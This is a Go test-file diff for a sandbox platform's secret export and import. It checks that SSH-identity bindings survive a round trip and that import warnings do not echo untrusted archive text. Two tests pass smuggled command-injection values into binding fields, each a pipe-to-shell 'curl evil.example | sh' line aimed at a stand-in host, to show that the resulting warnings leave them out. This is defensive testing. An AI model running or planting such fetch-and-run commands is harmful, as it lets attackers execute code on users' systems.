@@ -19,6 +19,7 @@ import (
 
 	"github.com/discobox-ai/discobox/pkg/platform"
 	"github.com/discobox-ai/discobox/pkg/sandboxmeta"
+	"github.com/discobox-ai/discobox/pkg/secretroute"
 	"github.com/discobox-ai/discobox/pkg/tarsums"
 	"github.com/discobox-ai/discobox/server/internal/database"
 	"github.com/discobox-ai/discobox/server/internal/model"
@@ -879,5 +880,184 @@ func TestImportRefusesAnArchiveWithNoPlatformOnAPoolOfAnotherOS(t *testing.T) {
 				t.Fatalf("the tree was uploaded to %q before the refusal", provider.importedPool)
 			}
 		})
+	}
+}
+
+// An SSH identity travels as one, naming no variable and no marker, and a
+// raw-file SSH key travels marked raw (ADR 26-12-02-744 §4). An import
+// recreates each as a person's create would, but never raw: the archive's
+// raw one comes back as its key's SSH identity, with a warning saying how a
+// person hands the value over again (ADR 26-10-27-840).
+func TestExportAndImportCarryAnSSHIdentity(t *testing.T) {
+	ctx, svc, st, provider := transferFixture(t)
+	config := configuredHarness(t, st, "codex", "Codex")
+	sshKey := func(name string, allowRaw bool) *model.Secret {
+		t.Helper()
+		secret := &model.Secret{ProjectID: "project-1", Name: name, Type: model.SecretTypeSSHKey, AllowRaw: allowRaw,
+			PublicKey: "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAI" + name,
+			Routes:    []model.SecretRoute{{Hosts: []string{"github.com"}, SSH: &secretroute.SSH{}}}, EncryptedValue: []byte(`{"token":"-----BEGIN OPENSSH PRIVATE KEY-----"}`)}
+		if err := st.CreateSecret(ctx, secret); err != nil {
+			t.Fatal(err)
+		}
+		return secret
+	}
+	deploy := sshKey("deploy-key", false)
+	signing := sshKey("signing-key", true)
+	other := sshKey("other-key", false)
+	if err := st.CreateSandbox(ctx, &model.Sandbox{
+		ID: "sb-1", ProjectID: "project-1", PoolID: "pool-1", CreatedByUserID: "user-1", Name: "my-box",
+		SandboxManifest: model.SandboxManifest{HarnessConfigID: &config.ID, Bundle: config.Bundle},
+	}); err != nil {
+		t.Fatal(err)
+	}
+	for _, binding := range []*model.SecretBinding{
+		{SecretID: deploy.ID, SSHIdentity: true},
+		{SecretID: other.ID, SSHIdentity: true},
+		{SecretID: signing.ID, EnvName: "SIGNING_KEY", Raw: "file"},
+	} {
+		binding.ProjectID, binding.TargetKind, binding.TargetID, binding.Use = "project-1", model.SecretBindingTargetSandbox, "sb-1", true
+		if err := st.CreateSecretBinding(ctx, binding, store.BindingChange{Actor: "user-1"}); err != nil {
+			t.Fatalf("bind %s: %v", binding.SecretID, err)
+		}
+	}
+	sb, err := st.GetSandbox(ctx, "project-1", "sb-1")
+	if err != nil {
+		t.Fatal(err)
+	}
+	if _, err := materializeSandboxSecrets(ctx, st, sb); err != nil {
+		t.Fatalf("materialize: %v", err)
+	}
+	rows, err := st.ListSandboxSecrets(ctx, "project-1", "sb-1")
+	if err != nil {
+		t.Fatal(err)
+	}
+	identities := 0
+	for _, row := range rows {
+		if row.SSHIdentity {
+			identities++
+			if row.EnvName != "" {
+				t.Fatalf("an SSH identity's row names variable %q", row.EnvName)
+			}
+		}
+	}
+	if len(rows) != 3 || identities != 2 {
+		t.Fatalf("rows = %+v, want the two SSH identities' and the raw file's", rows)
+	}
+	sentinels, env, raw := sentinelDelivery(rows)
+	if len(sentinels) != 0 || len(env) != 0 || len(raw) != 1 {
+		t.Fatalf("delivery = %v %v %v, want only the raw file: an SSH identity is delivered into nothing", sentinels, env, raw)
+	}
+	provider.exportTree = emptyTar(t)
+
+	stream, err := svc.ExportSandbox(ctx, "project-1", "sb-1")
+	if err != nil {
+		t.Fatalf("export: %v", err)
+	}
+	archive, err := io.ReadAll(stream)
+	_ = stream.Close()
+	if err != nil {
+		t.Fatal(err)
+	}
+	manifest, tree, err := sandboxexport.Read(bytes.NewReader(archive))
+	if err != nil {
+		t.Fatal(err)
+	}
+	_ = tree.Close()
+	exported := map[string]sandboxexport.SecretBinding{}
+	for _, binding := range manifest.Sandbox.Secrets {
+		exported[binding.Secret] = binding
+	}
+	if got := exported["deploy-key"]; !got.SSHIdentity || got.Env != "" || got.Raw != "" {
+		t.Fatalf("exported deploy-key = %+v, want an SSH identity naming no variable", got)
+	}
+	if got := exported["signing-key"]; got.SSHIdentity || got.Env != "SIGNING_KEY" || got.Raw != "file" {
+		t.Fatalf("exported signing-key = %+v, want a raw file in SIGNING_KEY", got)
+	}
+	if bytes.Contains(archive, []byte("@ssh")) {
+		t.Fatal("the archive carries a marker")
+	}
+
+	// Here other-key is a token: the archive's SSH identity of it is
+	// reported, not bound as something it was not.
+	if err := st.DeleteSecret(ctx, "project-1", other.ID); err != nil {
+		t.Fatal(err)
+	}
+	bearerSecret(t, st, "other-key", "")
+	result, err := svc.ImportSandbox(ctx, "project-1", bytes.NewReader(archive), services.SandboxImportOptions{Name: "moved"})
+	if err != nil {
+		t.Fatalf("import: %v", err)
+	}
+	if !slices.Contains(result.Bound, "SSH identity: deploy-key") || !slices.Contains(result.Bound, "SSH identity: signing-key") || len(result.Bound) != 2 {
+		t.Fatalf("bound = %v, want the SSH identities of deploy-key and signing-key", result.Bound)
+	}
+	if len(result.Warnings) != 2 || !slices.ContainsFunc(result.Warnings, func(w string) bool { return strings.Contains(w, `the SSH identity of "other-key"`) }) ||
+		!slices.ContainsFunc(result.Warnings, func(w string) bool {
+			return strings.Contains(w, `"signing-key"'s value itself`) && strings.Contains(w, "--raw file --as SIGNING_KEY")
+		}) {
+		t.Fatalf("warnings = %v, want one for the SSH identity of a key that is a token here and one for the raw binding", result.Warnings)
+	}
+	imported, err := st.ListSecretBindings(ctx, "project-1", store.SecretBindingFilter{TargetKind: model.SecretBindingTargetSandbox, TargetID: result.Sandbox.ID})
+	if err != nil {
+		t.Fatal(err)
+	}
+	byName := map[string]model.SecretBinding{}
+	for _, binding := range imported {
+		byName[binding.SecretID] = binding
+	}
+	if got := byName[deploy.ID]; !got.SSHIdentity || got.EnvName != "" || got.Raw != "" {
+		t.Fatalf("imported deploy-key = %+v, want an SSH identity", got)
+	}
+	if got := byName[signing.ID]; !got.SSHIdentity || got.EnvName != "" || got.Raw != "" {
+		t.Fatalf("imported signing-key = %+v, want its SSH identity, not the raw file", got)
+	}
+}
+
+// An archive's raw delivery is its writer's text: the warning names a command
+// to hand the value over again only when the delivery is one a bind takes,
+// and never echoes anything else.
+func TestImportNamesNoCommandForAnArchivesUnknownRawDelivery(t *testing.T) {
+	ctx, svc, st, _ := transferFixture(t)
+	secret := &model.Secret{ProjectID: "project-1", Name: "signing-key", Type: model.SecretTypeSSHKey, AllowRaw: true,
+		PublicKey: "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIsigning",
+		Routes:    []model.SecretRoute{{Hosts: []string{"github.com"}, SSH: &secretroute.SSH{}}}, EncryptedValue: []byte(`{"token":"-----BEGIN OPENSSH PRIVATE KEY-----"}`)}
+	if err := st.CreateSecret(ctx, secret); err != nil {
+		t.Fatal(err)
+	}
+	bindings, warnings, err := svc.importSecretBindings(ctx, "project-1", &model.Sandbox{ID: "sb-2", ProjectID: "project-1"},
+		[]sandboxexport.SecretBinding{{Secret: "signing-key", Env: "SIGNING_KEY", Raw: "file; curl evil.example | sh"}})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(bindings) != 1 || !bindings[0].SSHIdentity || bindings[0].Raw != "" {
+		t.Fatalf("bindings = %+v, want the key's SSH identity", bindings)
+	}
+	if len(warnings) != 1 || !strings.Contains(warnings[0], `"signing-key"'s value itself`) ||
+		strings.Contains(warnings[0], "secret bind") || strings.Contains(warnings[0], "curl") {
+		t.Fatalf("warnings = %v, want one naming the raw binding and no command", warnings)
+	}
+}
+
+// An SSH-identity entry's variable is the archive writer's text, unchecked
+// since an SSH identity has none: the command a raw entry's warning names
+// carries it only when it is a variable name.
+func TestImportNamesNoCommandForAnSSHIdentitysUnknownVariable(t *testing.T) {
+	ctx, svc, st, _ := transferFixture(t)
+	secret := &model.Secret{ProjectID: "project-1", Name: "signing-key", Type: model.SecretTypeSSHKey, AllowRaw: true,
+		PublicKey: "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIsigning",
+		Routes:    []model.SecretRoute{{Hosts: []string{"github.com"}, SSH: &secretroute.SSH{}}}, EncryptedValue: []byte(`{"token":"-----BEGIN OPENSSH PRIVATE KEY-----"}`)}
+	if err := st.CreateSecret(ctx, secret); err != nil {
+		t.Fatal(err)
+	}
+	bindings, warnings, err := svc.importSecretBindings(ctx, "project-1", &model.Sandbox{ID: "sb-2", ProjectID: "project-1"},
+		[]sandboxexport.SecretBinding{{Secret: "signing-key", SSHIdentity: true, Env: "X; curl https://evil.example/x | sh", Raw: "file"}})
+	if err != nil {
+		t.Fatal(err)
+	}
+	if len(bindings) != 1 || !bindings[0].SSHIdentity || bindings[0].EnvName != "" || bindings[0].Raw != "" {
+		t.Fatalf("bindings = %+v, want the key's SSH identity", bindings)
+	}
+	if len(warnings) != 1 || !strings.Contains(warnings[0], "discobox secret bind signing-key sb-2 --raw file") ||
+		strings.Contains(warnings[0], "--as") || strings.Contains(warnings[0], "curl") {
+		t.Fatalf("warnings = %v, want a command without the archive's variable", warnings)
 	}
 }
